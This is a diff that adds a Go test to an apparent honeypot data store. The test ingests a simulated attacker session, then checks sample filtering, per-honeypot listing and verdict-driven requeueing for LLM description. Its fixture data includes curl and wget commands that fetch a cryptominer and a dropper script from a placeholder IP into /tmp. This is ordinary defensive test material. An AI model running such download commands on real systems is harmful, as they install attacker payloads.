@@ -314,3 +314,102 @@ func TestPublicKeyLinksAlterEgosAcrossDifferentIPs(t *testing.T) {
 		t.Fatalf("expected shared_pubkey alter-ego link %s <-> %s, got %+v", s1.PersonalityHash, s2.PersonalityHash, p1.AlterEgos)
 	}
 }
+
+func TestSamplesBrowseFilterAndVerdictRequeue(t *testing.T) {
+	ctx := context.Background()
+	st, err := Open(ctx, "")
+	if err != nil {
+		t.Fatalf("open master store: %v", err)
+	}
+	t.Cleanup(func() {
+		if err := st.Close(); err != nil {
+			t.Errorf("close store: %v", err)
+		}
+	})
+
+	now := time.Now().UTC().Truncate(time.Second)
+	hostileSHA := "1111111111111111111111111111111111111111111111111111111111111111"
+	pendingSHA := "2222222222222222222222222222222222222222222222222222222222222222"
+
+	sid, _, err := st.IngestSession(ctx, &ingest.SessionBundle{
+		Sensor:    "sensor-sol",
+		SID:       "samp-1",
+		Env:       "solaris11",
+		Hostname:  "sparky-t4",
+		OS:        "Oracle Solaris 11.2",
+		Arch:      "sparc64",
+		User:      "root",
+		RemoteIP:  "203.0.113.55",
+		StartTime: now,
+		EndTime:   now.Add(5 * time.Second),
+		Samples: []ingest.Sample{
+			{
+				TS:       now.Add(time.Second),
+				SHA256:   hostileSHA,
+				Size:     65536,
+				FileType: "ELF 64-bit x86_64",
+				Op:       "write",
+				Path:     "/tmp/.xmrig",
+				Command:  "curl -fsSL http://198.51.100.9/x -o /tmp/.xmrig",
+				Verdict:  `{"status":"analyzed","severity":"hostile","reason":"Monero cryptominer","findings":[{"id":"mining/stratum","desc":"Stratum mining pool protocol","crit":5}]}`,
+			},
+			{
+				TS:       now.Add(2 * time.Second),
+				SHA256:   pendingSHA,
+				Size:     420,
+				FileType: "Bash script",
+				Op:       "write",
+				Path:     "/tmp/drop.sh",
+				Command:  "wget http://198.51.100.9/drop.sh -O /tmp/drop.sh",
+			},
+		},
+	})
+	if err != nil {
+		t.Fatalf("ingest session with samples: %v", err)
+	}
+
+	got, err := st.GetSample(ctx, hostileSHA)
+	if err != nil {
+		t.Fatalf("get sample: %v", err)
+	}
+	if got.FileType != "ELF 64-bit x86_64" || got.Outcome != "hostile" || len(got.Findings) != 1 {
+		t.Fatalf("unexpected sample dossier: %+v", got)
+	}
+	if len(got.Honeypots) != 1 || len(got.Paths) != 1 || len(got.Commands) != 1 {
+		t.Fatalf("expected enriched honeypots/paths/commands, got %+v", got)
+	}
+
+	hostileList, err := st.ListSamplesFiltered(ctx, "hostile", "", 20, 0)
+	if err != nil || len(hostileList) != 1 || hostileList[0].SHA256 != hostileSHA {
+		t.Fatalf("hostile filter mismatch: len=%d err=%v", len(hostileList), err)
+	}
+	pendingList, err := st.ListSamplesFiltered(ctx, "pending", "drop.sh", 20, 0)
+	if err != nil || len(pendingList) != 1 || pendingList[0].SHA256 != pendingSHA {
+		t.Fatalf("pending+query filter mismatch: len=%d err=%v", len(pendingList), err)
+	}
+
+	hpSamples, err := st.ListSamplesByHoneypot(ctx, "sensor-sol", "sparky-t4", "solaris11", 10)
+	if err != nil || len(hpSamples) != 2 {
+		t.Fatalf("expected 2 honeypot samples, got %d err=%v", len(hpSamples), err)
+	}
+
+	sess, err := st.GetSession(ctx, sid)
+	if err != nil || len(sess.SampleViews) != 2 {
+		t.Fatalf("expected 2 enriched session sample views, got %d err=%v", len(sess.SampleViews), err)
+	}
+
+	// Mark pending sample described, then verify a retroactive Beamline verdict re-queues it.
+	if err := st.SaveSampleDesc(ctx, pendingSHA, "Initial placeholder description."); err != nil {
+		t.Fatalf("save sample desc: %v", err)
+	}
+	if err := st.UpdateVerdict(ctx, pendingSHA, `{"status":"analyzed","severity":"suspicious","reason":"Dropper shell script"}`); err != nil {
+		t.Fatalf("update verdict: %v", err)
+	}
+	updated, err := st.GetSample(ctx, pendingSHA)
+	if err != nil {
+		t.Fatalf("get updated sample: %v", err)
+	}
+	if updated.Outcome != "suspicious" || updated.LLMStatus != "pending" {
+		t.Fatalf("expected UpdateVerdict to set suspicious + requeue llm_status=pending, got outcome=%s status=%s", updated.Outcome, updated.LLMStatus)
+	}
+}
